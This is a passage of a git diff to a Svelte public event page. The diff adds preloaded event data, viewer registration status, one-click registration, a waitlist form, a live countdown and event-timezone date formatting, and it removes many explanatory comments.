@@ -4,20 +4,26 @@
 	import { sanitizeHtml } from '$lib/security/sanitizeHtml';
 	import { goto } from '$app/navigation';
 	import { page } from '$app/stores';
+	import Icon from '@iconify/svelte';
 	import SubscribeModal from '$lib/components/SubscribeModal.svelte';
-	// C-14 — plain-text preview helper. Replaces two `{@html}` sinks that fed a
-	// regex tag-strip straight back into the HTML parser.
-	import { stripTagsForPreview } from '$lib/utils/textPreview';
 	import Seo from '$lib/components/Seo.svelte';
 	import JoinMeetingCard from '$lib/components/JoinMeetingCard.svelte';
 	import AddToCalendarMenu from '$lib/components/AddToCalendarMenu.svelte';
 	import { publicSubscribeToCollection } from '$lib/services/collection.services';
-	import { getEventDays, getPublicEventPage } from '$lib/services/event.services';
+	import {
+		getEventDays,
+		getPublicEventPage,
+		getPublicSeats,
+		getViewerEventStatus,
+		joinEventWaitlist,
+		type PublicEventFeatures,
+		type ViewerEventStatus
+	} from '$lib/services/event.services';
 	import {
 		getCommunitiesByLinkTarget,
 		type StandaloneCommunity
 	} from '$lib/services/community.services';
-	import { authState, isAuthenticated } from '$lib/stores/auth.store';
+	import { authState, getToken, isAuthenticated } from '$lib/stores/auth.store';
 	import { setEventSlug } from '$lib/stores/eventSlug';
 	import { activeEventPageFont, activeEventPageTheme, getEventTheme, setEventTheme } from '$lib/stores/eventTheme';
 	import { toast } from '$lib/stores/toast.store';
@@ -26,10 +32,10 @@
 	import { resolveThemeFont } from '$lib/utils/themeFonts';
 	import { formatMoney, majorToKobo } from '$lib/utils/money';
 	import { clearPaymentCallbackFromUrl, parsePaymentCallback } from '$lib/utils/paymentCallback';
-	import { onMount } from 'svelte';
+	import { onDestroy, onMount, tick } from 'svelte';
 	import RegistrationModal from '../components/modal/RegistrationModal.svelte';
-	import OrganiserList from '../components/OrganiserList.svelte';
-	import PromoterCard from '../components/PromoterCard.svelte';
+	import AttendeeStatusCard from '../components/AttendeeStatusCard.svelte';
+	import EventSidebarMeta from '../components/EventSidebarMeta.svelte';
 	import { formatInZone, formatDateInZone, zoneAbbreviation } from '$lib/utils/eventTime';
 
 	export let data: any = {};
@@ -40,56 +46,179 @@
 	let selectedTicket = '';
 	let ticketQuantity: Record<string, number> = {};
 	let showAddModal = false;
-	let loading = true;
+	let loading = !data?.publicEventData?.event;
 	let error = '';
 
 	// Data from API
-	let event: any = null;
-	let ticketTypes: any[] = [];
-	let organizers: any[] = [];
-	let attendeeCount = 0;
-	let attendingSample: any[] = [];
-	// Public-page display controls. Privacy-first defaults: names hidden.
-	let pageSettings = { showAttendeeCount: true, showAttendeeNames: false, showCoOrganizers: true };
-	let collectionInfo: any = null;
-	let registrationFields: any[] = [];
-	let organizerProfile: any = null;
+	let event: any = data?.publicEventData?.event ?? null;
+	let ticketTypes: any[] = data?.publicEventData?.ticketTypes ?? [];
+	let organizers: any[] = data?.publicEventData?.organizers ?? [];
+	let attendeeCount = data?.publicEventData?.attendeeCount ?? 0;
+	let attendingSample: any[] = data?.publicEventData?.attendingSample ?? [];
+	let pageSettings = {
+		showAttendeeCount: true,
+		showAttendeeNames: false,
+		showCoOrganizers: true,
+		...(data?.publicEventData?.pageSettings ?? {})
+	};
+	let collectionInfo: any = data?.publicEventData?.collection ?? null;
+	let registrationFields: any[] = data?.publicEventData?.registrationFields ?? [];
+	let organizerProfile: any = data?.publicEventData?.organizerProfile ?? null;
 	let paymentSuccess = false;
 	let paymentFailed = false;
 	let paymentRegId = '';
-	let eventDaysData: any[] = [];
-	/**
-	 * Celebration-layer flags, RESOLVED server-side.
-	 *
-	 * `guestContributions.enabled` here is already the AND of the legacy
-	 * `donationsEnabled` master switch and the config block, and
-	 * `giftRegistry.enabled` already accounts for `showOnPublicPage`. Never
-	 * re-derive either from `event.*` on this page.
-	 */
-	let features: import('$lib/services/event.services').PublicEventFeatures | null = null;
-	/** Public contributor wall — names + notes only; per-person amounts never leave the server. */
+	let eventDaysData: any[] = data?.publicEventData?.eventDays ?? [];
+	let features: PublicEventFeatures | null = data?.publicEventData?.features ?? null;
 	let contributorWall: { name: string; message: string | null; at: string }[] = [];
 	let contributorSummary = { contributorCount: 0, raisedKobo: 0 };
 	let linkedCommunities: StandaloneCommunity[] = [];
 
-	let themeColor: Color = DEFAULT_THEME;
-	$: if (eventId) themeColor = getEventTheme(eventId);
+	// Viewer intelligence & state
+	let viewerStatus: ViewerEventStatus | null = null;
+	let showRegisterAnother = false;
+	let resumeRegistrationPayload: {
+		registrationId: string;
+		ticketTypeId?: string;
+		registrationToken?: string | null;
+		isGroupLead?: boolean;
+		groupId?: string | null;
+	} | null = null;
+	let lastLoadedAuthUserId: string | null = null;
+
+	// One-click & Waitlist states
+	let oneClickSubmitting = false;
+	let selectedTicketHasSeatLayout = false;
+	let seatCheckTicketId = '';
+	let waitlistFirstName = '';
+	let waitlistLastName = '';
+	let waitlistEmail = '';
+	let waitlistSubmitting = false;
+	let waitlistJoinedEntry: any = null;
+	let waitlistError = '';
+
+	// Mobile Sticky Bar + Live Countdown
+	let registrationCardEl: HTMLDivElement | null = null;
+	let registrationCardVisible = true;
+	let cardObserver: IntersectionObserver | null = null;
+	let nowTick = Date.now();
+	let countdownTimer: ReturnType<typeof setInterval> | null = null;
+
+	let themeColor: Color = data?.publicEventData?.event?.themeColor
+		? resolveTheme(data.publicEventData.event.themeColor)
+		: DEFAULT_THEME;
+	$: if (eventId && !event?.themeColor) themeColor = getEventTheme(eventId);
+
+	function applyPublicData(d: any) {
+		if (!d?.event) return;
+		event = d.event;
+		ticketTypes = d.ticketTypes ?? [];
+		organizers = d.organizers ?? [];
+		attendeeCount = d.attendeeCount ?? 0;
+		attendingSample = d.attendingSample ?? [];
+		if (d.pageSettings) pageSettings = { ...pageSettings, ...d.pageSettings };
+		collectionInfo = d.collection ?? null;
+		registrationFields = d.registrationFields ?? [];
+		organizerProfile = d.organizerProfile ?? null;
+		features = d.features ?? null;
+		if (Array.isArray(d.eventDays)) {
+			eventDaysData = d.eventDays;
+		}
+		if (!selectedTicket && ticketTypes.length > 0) {
+			const available = ticketTypes.find((t: any) => isTicketAvailable(t));
+			selectedTicket = available?._id ?? '';
+		}
+		const matched = resolveTheme(event.themeColor);
+		setEventTheme(eventId, matched);
+		themeColor = matched;
+		activeEventPageTheme.set(matched);
+		activeEventPageFont.set(resolveThemeFont(event.themeFont));
+		if (event.customLinkSlug) {
+			setEventSlug(eventId, event.customLinkSlug);
+		}
+	}
+
+	if (data?.publicEventData?.event && !selectedTicket && ticketTypes.length > 0) {
+		const available = ticketTypes.find((t: any) => isTicketAvailable(t));
+		selectedTicket = available?._id ?? '';
+	}
+
+	async function loadViewerState() {
+		if (!eventId) return;
+		viewerStatus = await getViewerEventStatus(eventId);
+	}
+
+	async function refreshAfterRegistration() {
+		if (!eventId) return;
+		try {
+			const [pubData, vStatus] = await Promise.all([
+				getPublicEventPage(eventId).catch(() => null),
+				getViewerEventStatus(eventId)
+			]);
+			if (pubData) applyPublicData(pubData);
+			viewerStatus = vStatus;
+			showRegisterAnother = false;
+			resumeRegistrationPayload = null;
+		} catch {
+			/* ignore */
+		}
+	}
+
+	function setupIntersectionObserver() {
+		if (typeof IntersectionObserver === 'undefined' || !registrationCardEl) return;
+		if (cardObserver) cardObserver.disconnect();
+		cardObserver = new IntersectionObserver(
+			(entries) => {
+				if (entries[0]) {
+					registrationCardVisible = entries[0].isIntersecting;
+				}
+			},
+			{ threshold: 0.08 }
+		);
+		cardObserver.observe(registrationCardEl);
+	}
+
+	$: if (registrationCardEl) {
+		setupIntersectionObserver();
+	}
+
+	$: if (eventId && selectedTicket && selectedTicket !== seatCheckTicketId) {
+		seatCheckTicketId = selectedTicket;
+		getPublicSeats(eventId, selectedTicket)
+			.then((res) => {
+				selectedTicketHasSeatLayout = !!(res?.layout && res.layout.elements?.length > 0);
+			})
+			.catch(() => {
+				selectedTicketHasSeatLayout = false;
+			});
+	}
+
+	$: if (!showAddModal && resumeRegistrationPayload) {
+		resumeRegistrationPayload = null;
+	}
+
+	$: if ($isAuthenticated && $authState.user) {
+		const uid = $authState.user.id;
+		if (!waitlistEmail) {
+			const fullName = ($authState.activeProfile?.name || '').trim();
+			const parts = fullName.split(/\s+/).filter(Boolean);
+			waitlistFirstName = parts[0] || '';
+			waitlistLastName = parts.slice(1).join(' ') || '';
+			waitlistEmail = $authState.user.email || '';
+		}
+		if (uid && uid !== lastLoadedAuthUserId && eventId && !loading) {
+			lastLoadedAuthUserId = uid;
+			loadViewerState();
+		}
+	}
 
 	onMount(async () => {
 		if (!eventId) return;
+		lastLoadedAuthUserId = $authState.user?.id ?? null;
 
-		/**
-		 * GAP 9 — capture `?ref=CODE` from a promoter's link.
-		 *
-		 * sessionStorage, NOT localStorage, and keyed per event. localStorage
-		 * would carry a code from one event into a completely unrelated one
-		 * weeks later and pay commission on a sale that promoter had nothing to
-		 * do with. Session scope also means closing the tab ends the claim,
-		 * which is the honest reading of "they came through this link".
-		 *
-		 * The click beacon is fired here rather than server-side because this
-		 * is where a real human actually opened the page.
-		 */
+		countdownTimer = setInterval(() => {
+			nowTick = Date.now();
+		}, 60_000);
+
 		try {
 			const ref = new URLSearchParams(window.location.search).get('ref');
 			if (ref) {
@@ -103,65 +232,39 @@
 		}
 
 		try {
-			const data = await getPublicEventPage(eventId);
-			event = data.event;
-			ticketTypes = data.ticketTypes;
-			organizers = data.organizers;
-			attendeeCount = data.attendeeCount ?? 0;
-			attendingSample = data.attendingSample;
-			if (data.pageSettings) pageSettings = { ...pageSettings, ...data.pageSettings };
-			collectionInfo = data.collection;
-			registrationFields = data.registrationFields ?? [];
-			organizerProfile = data.organizerProfile ?? null;
-			features = data.features ?? null;
+			if (data?.publicEventData?.event && (data.publicEventData.event._id ?? data.publicEventData.event.id) === eventId) {
+				applyPublicData(data.publicEventData);
+			} else {
+				const freshData = await getPublicEventPage(eventId);
+				applyPublicData(freshData);
+				if (event?.isMultiDay && event?.eventDays?.length > 0 && !freshData.eventDays) {
+					eventDaysData = await getEventDays(eventId).catch(() => []);
+				}
+			}
 
-			getCommunitiesByLinkTarget('EVENT', eventId)
-				.then((comms) => {
-					linkedCommunities = comms;
-				})
-				.catch(() => {});
-
-			// The contributor wall is decoration on an otherwise-working page —
-			// loaded separately and never allowed to break the render.
-			if (features?.guestContributions?.enabled && features.guestContributions.showOnPublicPage) {
-				import('$lib/services/contribution.services')
-					.then(({ getContributorWall }) => getContributorWall('EVENT', eventId))
-					.then((wall) => {
-						contributorWall = wall.data;
-						contributorSummary = wall.summary;
+			// Parallel non-blocking hydration for viewer state, linked communities, and contributor wall
+			const tasks: Promise<any>[] = [
+				loadViewerState(),
+				getCommunitiesByLinkTarget('EVENT', eventId)
+					.then((comms) => {
+						linkedCommunities = comms;
 					})
-					.catch(() => {});
+					.catch(() => {})
+			];
+
+			if (features?.guestContributions?.enabled && features.guestContributions.showOnPublicPage) {
+				tasks.push(
+					import('$lib/services/contribution.services')
+						.then(({ getContributorWall }) => getContributorWall('EVENT', eventId))
+						.then((wall) => {
+							contributorWall = wall.data;
+							contributorSummary = wall.summary;
+						})
+						.catch(() => {})
+				);
 			}
 
-			// Auto-select first available ticket
-			if (ticketTypes.length > 0) {
-				const available = ticketTypes.find((t: any) => isTicketAvailable(t));
-				selectedTicket = available?._id ?? '';
-			}
-
-			// Apply the organizer's theme. `resolveTheme` also maps retired
-			// palettes ("White Black") and events saved without a theme to the
-			// current default, so every event renders a real palette.
-			{
-				const matched = resolveTheme(event.themeColor);
-				setEventTheme(eventId, matched);
-				themeColor = matched;
-				activeEventPageTheme.set(matched);
-				activeEventPageFont.set(resolveThemeFont(event.themeFont));
-			}
-
-			// Store slug for sub-page URL rewriting
-			if (event.customLinkSlug) {
-				setEventSlug(eventId, event.customLinkSlug);
-			}
-
-			// Fetch event days for multi-day events
-			if (event.isMultiDay && event.eventDays?.length > 0) {
-				try {
-					// Use eventDays from the public page response if available, otherwise fetch
-					eventDaysData = data.eventDays ?? await getEventDays(eventId);
-				} catch { eventDaysData = []; }
-			}
+			await Promise.all(tasks);
 		} catch (e: any) {
 			const msg = e.message ?? '';
 			if (msg.includes('fetch') || msg.includes('Failed to fetch') || msg.includes('NetworkError') || msg.includes('not running')) {
@@ -173,15 +276,10 @@
 			}
 		} finally {
 			loading = false;
+			await tick();
+			setupIntersectionObserver();
 		}
 
-		// FE-P0-05: parse the gateway-callback URL params through a single
-		// helper. The webhook is the canonical settlement path
-		// (services/payment/src/services/WebhookService.ts) — webhooks are
-		// fully idempotent end-to-end via `WebhookEvent`, so we DO NOT call
-		// `verify-and-settle` here. The only thing left to do client-side is
-		// finalize the registration (which itself is idempotent). The success
-		// banner is purely cosmetic.
 		const callback = parsePaymentCallback(window.location.search);
 		if (callback.status === 'success' && callback.registrationId) {
 			const EVENT_URL = import.meta.env.VITE_EVENT_API_URL;
@@ -194,22 +292,20 @@
 			paymentSuccess = true;
 			paymentRegId = callback.registrationId;
 			clearPaymentCallbackFromUrl();
+			await refreshAfterRegistration();
 		} else if (callback.status === 'failed') {
 			paymentFailed = true;
 			clearPaymentCallbackFromUrl();
 		}
 	});
 
+	onDestroy(() => {
+		if (cardObserver) cardObserver.disconnect();
+		if (countdownTimer) clearInterval(countdownTimer);
+	});
+
 	// Helpers
 
-	/**
-	 * H-75 — the zone the event happens in, for every formatter below.
-	 *
-	 * Falls back to the viewer's zone only when the event carries none. That
-	 * fallback is honest: with no `event.timeZone` there is nothing else to
-	 * render in, and `zoneAbbreviation` will then label it with the viewer's
-	 * zone rather than claiming the event's.
-	 */
 	$: eventZone =
 		(event?.timeZone as string) ||
 		(() => {
@@ -220,15 +316,6 @@
 			}
 		})();
 
-	/**
-	 * H-75 — formatted **in the event's zone**.
-	 *
-	 * `toLocaleDateString` with no `timeZone` option formats in the *runtime's*
-	 * zone. For an evening event that means the date itself can be wrong: a
-	 * 9:00 PM Lagos event on the 5th is 4:00 PM New York on the 5th, but a
-	 * 1:00 AM Lagos event on the 6th renders as the 5th in New York. **The
-	 * attendee reads the wrong day for an event they have paid for.**
-	 */
 	function formatEventDate(dt: string): string {
 		if (!dt) return 'Date TBD';
 		return formatDateInZone(dt, eventZone, {
@@ -238,25 +325,6 @@
 		});
 	}
 
-	/**
-	 * H-75 — **the digits and the label now come from the same zone.**
-	 *
-	 * This formatted with `toLocaleTimeString` and no `timeZone` option — the
-	 * viewer's zone — and then appended `tz`, which is `event.timeZone`. So a
-	 * 7:00 PM Lagos event viewed from New York rendered **"2:00 PM
-	 * Africa/Lagos"**: a real time, a real zone name, and a statement that is
-	 * false.
-	 *
-	 * The label is now a short abbreviation derived from the same instant and
-	 * zone used for the digits (`WAT`, `GMT+1`), rather than the raw IANA name.
-	 * The IANA name looks authoritative, which is part of why the mismatch was
-	 * hard to notice.
-	 *
-	 * The same-day comparison is made **in the event's zone** too, using the
-	 * formatted date strings — comparing `getDate()` on two `Date` objects
-	 * compares them in the viewer's zone and can disagree with what is being
-	 * displayed.
-	 */
 	function formatEventTime(start: string, end: string, tz: string): string {
 		if (!start) return '';
 		const zone = tz || eventZone;
@@ -280,19 +348,12 @@
 
 	function getMonth(dt: string): string {
 		if (!dt) return '';
-		return new Date(dt).toLocaleDateString('en-US', { month: 'short' });
+		return formatDateInZone(dt, eventZone, { month: 'short' });
 	}
 
 	function getDay(dt: string): string {
 		if (!dt) return '--';
-		return new Date(dt).getDate().toString();
-	}
-
-	function getLocationLabel(ev: any): string {
-		if (!ev) return 'Location TBD';
-		if (ev.eventType === 'VIRTUAL') return ev.locationDetails?.virtual?.platform ?? 'Virtual';
-		if (ev.locationDetails?.physical?.venueName) return ev.locationDetails.physical.venueName;
-		return 'Location TBD';
+		return formatDateInZone(dt, eventZone, { day: 'numeric' });
 	}
 
 	function getLocationAddress(ev: any): string {
@@ -309,16 +370,12 @@
 
 	function isTicketAvailable(ticket: any): boolean {
 		if (!ticket) return false;
-		const now = new Date();
-		// Block all tickets if event has ended
+		const now = new Date(nowTick);
 		if (event?.eventStatus === 'ENDED' || event?.eventStatus === 'CANCELLED') return false;
 		if (event?.endDateTime && new Date(event.endDateTime) < now) return false;
+		if (event?.registrationDeadline && new Date(event.registrationDeadline) < now) return false;
 		if (ticket.salesEndDate && new Date(ticket.salesEndDate) < now) return false;
 		if (ticket.salesStartDate && new Date(ticket.salesStartDate) > now) return false;
-		// FE-P3-02 (NEW-1.1, NEW-4.1) — atomic inventory. The backend exposes
-		// `soldCount` / `reservedCount` on TicketType. When the cap is hit
-		// we hide the ticket from the client to avoid a `SOLD_OUT` 409 round
-		// trip.
 		const cap = Number(ticket.quantityAvailable ?? 0);
 		if (cap > 0) {
 			const consumed = Number(ticket.soldCount ?? 0) + Number(ticket.reservedCount ?? 0);
@@ -327,11 +384,13 @@
 		return true;
 	}
 
-	/**
-	 * FE-P3-02 — "Only N left" hint. Returns the remaining seats when the
-	 * cap is set AND inventory is below 10. Returns `null` when the ticket
-	 * is unlimited (cap = 0) or above the threshold.
-	 */
+	function getTicketMaxQty(ticket: any): number {
+		const cap = Number(ticket?.quantityAvailable ?? 0);
+		if (cap <= 0) return maxGroupSize;
+		const remaining = Math.max(0, cap - Number(ticket?.soldCount ?? 0) - Number(ticket?.reservedCount ?? 0));
+		return Math.max(1, Math.min(maxGroupSize, remaining));
+	}
+
 	function getTicketRemaining(ticket: any): number | null {
 		const cap = Number(ticket?.quantityAvailable ?? 0);
 		if (!cap) return null;
@@ -342,21 +401,22 @@
 	}
 
 	function formatTicketPrice(ticket: any): string {
-		// FE-P0-01 / FE-P1-16: drive every ticket-price string from
-		// `formatMoney(amountKobo, currency)` so USD / GBP / EUR / ETH render
-		// with their proper symbol instead of `₦`. Until the backend serves
-		// `priceKobo` directly we convert the legacy major-unit `ticket.price`
-		// at the boundary exactly once via `majorToKobo`.
 		if (ticket.isFree || !ticket.price || ticket.price === 0) return 'Free';
 		const currency = ticket.currency ?? 'NGN';
 		return formatMoney(majorToKobo(ticket.price, currency), currency, { minimumFractionDigits: 0 });
 	}
 
-	function getTicketSalesEndLabel(ticket: any): string {
-		if (!ticket.salesEndDate) return '';
-		const d = new Date(ticket.salesEndDate);
-		if (d < new Date()) {
-			return `Sales ended ${d.toLocaleDateString('en-US', { month: 'short', day: 'numeric', year: 'numeric' })}, ${d.toLocaleTimeString('en-US', { hour: 'numeric', minute: '2-digit' })}`;
+	function getTicketSalesStatusLabel(ticket: any): string {
+		const now = new Date(nowTick);
+		if (ticket.salesStartDate && new Date(ticket.salesStartDate) > now) {
+			const d = new Date(ticket.salesStartDate);
+			return `Sales start ${formatDateInZone(d, eventZone, { month: 'short', day: 'numeric', year: 'numeric' })}`;
+		}
+		if (ticket.salesEndDate) {
+			const d = new Date(ticket.salesEndDate);
+			if (d < now) {
+				return `Sales ended ${formatDateInZone(d, eventZone, { month: 'short', day: 'numeric', year: 'numeric' })}, ${formatInZone(d, eventZone, { hour: 'numeric', minute: '2-digit', hour12: true })}`;
+			}
 		}
 		return '';
 	}
@@ -367,24 +427,95 @@
 	$: anyTicketAvailable = ticketTypes.some((t: any) => isTicketAvailable(t));
 	$: selectedTicketAvailable = selectedTicket ? isTicketAvailable(ticketTypes.find((t: any) => t._id === selectedTicket)) : false;
 	$: isFreeNoTicketEvent = ticketTypes.length === 0 && event?.registrationOpen === true;
+	$: isEventEndedOrCancelled = Boolean(
+		event?.eventStatus === 'ENDED' ||
+		event?.eventStatus === 'CANCELLED' ||
+		(event?.endDateTime && new Date(event.endDateTime).getTime() < nowTick)
+	);
+	$: isRegistrationDeadlinePassed = Boolean(
+		event?.registrationDeadline && new Date(event.registrationDeadline).getTime() < nowTick
+	);
+	$: isEventAtCapacity = Boolean(
+		event?.maxAttendees && attendeeCount >= Number(event.maxAttendees)
+	);
+	$: waitlistEligible = Boolean(
+		event?.waitlistEnabled &&
+		!isEventEndedOrCancelled &&
+		(
+			isEventAtCapacity ||
+			(!anyTicketAvailable && !isFreeNoTicketEvent) ||
+			((!event?.registrationOpen || isRegistrationDeadlinePassed) && event?.allowWaitlistAfterRegistrationCloses)
+		)
+	);
+
+	$: phoneSetting = event?.registrationFormSettings?.phoneEnabled ?? 'OFF';
+	$: ethSetting = event?.registrationFormSettings?.ethAddressEnabled ?? 'OFF';
+	$: solSetting = event?.registrationFormSettings?.solAddressEnabled ?? 'OFF';
+	$: selectedTicketObj = ticketTypes.find((t: any) => t._id === selectedTicket) ?? null;
+	$: selectedTicketIsFree = isFreeNoTicketEvent || Boolean(selectedTicketObj && (selectedTicketObj.isFree || !selectedTicketObj.price));
+	$: canOneClickRegister = Boolean(
+		$isAuthenticated &&
+		$authState.user?.email &&
+		selectedTicketIsFree &&
+		(!isGroupEnabled || selectedQuantity === 1) &&
+		registrationFields.length === 0 &&
+		!features?.ageRestriction?.enabled &&
+		phoneSetting !== 'REQUIRED' &&
+		ethSetting !== 'REQUIRED' &&
+		solSetting !== 'REQUIRED' &&
+		!selectedTicketHasSeatLayout
+	);
+
+	// Live / Countdown status pill
+	$: eventStatusPill = (() => {
+		if (!event || event.eventStatus === 'CANCELLED') return null;
+		const startMs = event.startDateTime ? new Date(event.startDateTime).getTime() : 0;
+		const endMs = event.endDateTime ? new Date(event.endDateTime).getTime() : 0;
+		if (event.eventStatus === 'ENDED' || (endMs > 0 && nowTick > endMs)) {
+			return { kind: 'ended', label: 'Event Ended' };
+		}
+		if (startMs > 0 && nowTick >= startMs && (!endMs || nowTick <= endMs)) {
+			return { kind: 'live', label: 'Happening Now' };
+		}
+		if (startMs > nowTick && startMs - nowTick <= 48 * 3600_000) {
+			const diffMin = Math.max(1, Math.ceil((startMs - nowTick) / 60_000));
+			if (diffMin >= 60) {
+				const hrs = Math.floor(diffMin / 60);
+				const mins = diffMin % 60;
+				return { kind: 'soon', label: mins > 0 ? `Starts in ${hrs}h ${mins}m` : `Starts in ${hrs}h` };
+			}
+			return { kind: 'soon', label: `Starts in ${diffMin}m` };
+		}
+		return null;
+	})();
 
 	function getRegisterButtonLabel(): string {
 		const ticket = ticketTypes.find(t => t._id === selectedTicket);
-		if (!ticket) return 'Register';
+		if (!ticket) return canOneClickRegister ? '1-Click Register' : 'Register';
 		const qty = ticketQuantity[selectedTicket] ?? 1;
-		if (ticket.requiresApproval) return qty > 1 ? `Request ${qty} Tickets` : 'Request to Get In';
-		if (ticket.isFree || !ticket.price) return qty > 1 ? `Register ${qty} Tickets` : 'Register';
-		// FE-P0-01: render the total via `formatMoney` so non-NGN currencies
-		// don't get a hardcoded `₦` symbol.
+		if (ticket.requiresApproval) {
+			if (canOneClickRegister) return '1-Click Request to Get In';
+			return qty > 1 ? `Request ${qty} Tickets` : 'Request to Get In';
+		}
+		if (ticket.isFree || !ticket.price) {
+			if (canOneClickRegister) return '1-Click Register';
+			return qty > 1 ? `Register ${qty} Tickets` : 'Register';
+		}
 		const currency = ticket.currency ?? 'NGN';
 		const totalKobo = majorToKobo(ticket.price, currency) * qty;
 		const formatted = formatMoney(totalKobo, currency, { minimumFractionDigits: 0 });
 		return qty > 1 ? `Register ${qty} Tickets — ${formatted}` : `Register — ${formatted}`;
 	}
 
+	function getStickyPriceLabel(): string {
+		if (isFreeNoTicketEvent) return 'Free';
+		const ticket = ticketTypes.find((t) => t._id === selectedTicket) ?? ticketTypes.find((t) => isTicketAvailable(t));
+		if (!ticket) return 'Tickets';
+		return formatTicketPrice(ticket);
+	}
+
 	$: attendingNames = attendingSample.map(g => [g.firstName, g.lastName].filter(Boolean).join(' ') || 'Guest').join(', ');
 	$: remainingCount = Math.max(0, attendeeCount - attendingSample.length);
-	// Display gating driven by the organizer's event-page settings.
 	$: showAttendeeCount = pageSettings?.showAttendeeCount !== false;
 	$: showAttendeeNames = pageSettings?.showAttendeeNames === true && attendingSample.length > 0;
 	$: showAttendingSection = showAttendeeCount || showAttendeeNames;
@@ -393,13 +524,165 @@
 		|| (organizers.length > 0 ? organizers[0].email : '')
 		|| '';
 
-	// Check if the current logged-in user is the organizer or an admin of this event
-	$: isEventOrganizer = $isAuthenticated && $authState.user
-		? (event?.organizerId === $authState.user.id || organizers.some((a: any) => a.userId === $authState.user?.id))
-		: false;
+	// Server-verified host check works even when showCoOrganizers is disabled
+	$: isEventOrganizer =
+		Boolean(viewerStatus?.isHost) ||
+		($isAuthenticated && $authState.user
+			? (event?.organizerId === $authState.user.id || organizers.some((a: any) => a.userId === $authState.user?.id))
+			: false);
+
+	$: hasParticipantBanner = Boolean(viewerStatus?.participantRole);
+	$: hasActiveRegistrationState = Boolean(
+		viewerStatus?.isAuthenticated && viewerStatus.status !== 'UNREGISTERED'
+	);
 
 	let showSubscribeModal = false;
 	let eventSubscribing = false;
+
+	async function handleShareEvent() {
+		const url = typeof window !== 'undefined' ? window.location.href : '';
+		if (!url) return;
+		if (typeof navigator !== 'undefined' && typeof navigator.share === 'function') {
+			try {
+				await navigator.share({ title: event?.title ?? 'Event on Rondwell', url });
+				return;
+			} catch (err: any) {
+				if (err?.name === 'AbortError') return;
+			}
+		}
+		try {
+			await navigator.clipboard.writeText(url);
+			toast.success('Event link copied!');
+		} catch {
+			toast.error('Could not copy event link');
+		}
+	}
+
+	async function handleOneClickRegister() {
+		if (oneClickSubmitting || !$authState.user?.email) return;
+		const EVENT_URL = import.meta.env.VITE_EVENT_API_URL;
+		const token = getToken();
+		const headers: Record<string, string> = token
+			? { 'Content-Type': 'application/json', Authorization: `Bearer ${token}` }
+			: { 'Content-Type': 'application/json' };
+		const fullName = ($authState.activeProfile?.name || '').trim();
+		const parts = fullName.split(/\s+/).filter(Boolean);
+		const fName = parts[0] || 'Guest';
+		const lName = parts.slice(1).join(' ') || 'Attendee';
+		const userEmail = $authState.user.email.trim().toLowerCase();
+
+		oneClickSubmitting = true;
+		try {
+			const attendeeRes = await fetch(`${EVENT_URL}/api/v1/events/${eventId}/attendees/register`, {
+				method: 'POST',
+				headers,
+				body: JSON.stringify({
+					email: userEmail,
+					firstName: fName,
+					lastName: lName,
+					ticketTypeId: selectedTicket || undefined
+				})
+			});
+			const attendeeData = await attendeeRes.json();
+			if (!attendeeRes.ok) {
+				throw new Error(attendeeData.message || 'Could not register attendee');
+			}
+			const registrationToken = attendeeData.registrationToken;
+			if (!registrationToken) {
+				throw new Error('Registration did not return a verification token.');
+			}
+			let refCode = '';
+			try {
+				refCode = sessionStorage.getItem(`rondwell_ref_${eventId}`) || '';
+			} catch { /* ignore */ }
+
+			const regRes = await fetch(`${EVENT_URL}/api/v1/events/${eventId}/registrations/register`, {
+				method: 'POST',
+				headers,
+				body: JSON.stringify({
+					eventId,
+					registrationToken,
+					ticketTypeId: selectedTicket || undefined,
+					...(refCode ? { promoterRefCode: refCode } : {}),
+					attendee_details: {
+						email: userEmail,
+						firstName: fName,
+						lastName: lName
+					},
+					form_answers: []
+				})
+			});
+			const regData = await regRes.json();
+			if (!regRes.ok) {
+				throw new Error(regData.message || regData.error || 'Registration failed');
+			}
+			const registrationId = regData.registration?.registration_id;
+			if (registrationId) {
+				await fetch(`${EVENT_URL}/api/v1/events/${eventId}/registrations/finalize/${registrationId}`, {
+					method: 'POST',
+					headers
+				});
+			}
+			toast.success(
+				selectedTicketObj?.requiresApproval
+					? 'Registration request submitted!'
+					: "You're registered!"
+			);
+			await refreshAfterRegistration();
+		} catch (e: any) {
+			toast.error(e?.message || '1-Click registration failed. Please try the form.');
+			showAddModal = true;
+		} finally {
+			oneClickSubmitting = false;
+		}
+	}
+
+	async function handleWaitlistSubmit() {
+		waitlistError = '';
+		const em = waitlistEmail.trim().toLowerCase();
+		if (!em || !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(em)) {
+			waitlistError = 'Please enter a valid email address.';
+			return;
+		}
+		if (!waitlistFirstName.trim()) {
+			waitlistError = 'First name is required.';
+			return;
+		}
+		waitlistSubmitting = true;
+		try {
+			const res = await joinEventWaitlist(eventId, {
+				email: em,
+				firstName: waitlistFirstName.trim(),
+				lastName: waitlistLastName.trim() || 'Guest'
+			});
+			waitlistJoinedEntry = res.waitlistEntry;
+			toast.success('You have been added to the waitlist!');
+			await refreshAfterRegistration();
+		} catch (e: any) {
+			waitlistError = e?.message || 'Unable to join waitlist.';
+		} finally {
+			waitlistSubmitting = false;
+		}
+	}
+
+	function handleResumePayment() {
+		if (!viewerStatus?.registrationId) return;
+		if (viewerStatus.ticketTypeId) {
+			selectedTicket = viewerStatus.ticketTypeId;
+		}
+		resumeRegistrationPayload = {
+			registrationId: viewerStatus.registrationId,
+			ticketTypeId: viewerStatus.ticketTypeId ?? undefined,
+			registrationToken: viewerStatus.resumeRegistrationToken,
+			isGroupLead: viewerStatus.isGroupLead,
+			groupId: viewerStatus.groupId
+		};
+		showAddModal = true;
+	}
+
+	function scrollToRegistrationCard() {
+		registrationCardEl?.scrollIntoView({ behavior: 'smooth', block: 'center' });
+	}
 
 	async function handleEventSubscribeClick() {
 		if (!collectionInfo?._id) return;
@@ -546,18 +829,28 @@
 				on:error={(e) => { (e.currentTarget as HTMLImageElement).src = '/events.png'; }}
 			/>
 
-			<!-- Organizer Access Card (only if user is the actual organizer/admin of this event) -->
+			<!-- Organizer Access Card (server-verified host access, works even when showCoOrganizers is disabled) -->
 			{#if isEventOrganizer}
 			<div
 				class="mb-4 mt-3 max-w-[378px] rounded-lg px-3 py-2.5 sm:px-4 sm:py-3"
 				style="background-color: {themeColor.cover}; border: 1px solid {themeColor.toggle};"
 			>
 				<div class="flex items-center justify-between gap-2">
-					<div class="max-w-[220px] text-xs leading-6 font-normal sm:text-sm" style="color: {themeColor.lightText};">
-						You have organizer <br /> access for this event.
+					<div class="max-w-[220px] text-xs leading-5 font-normal sm:text-sm" style="color: {themeColor.lightText};">
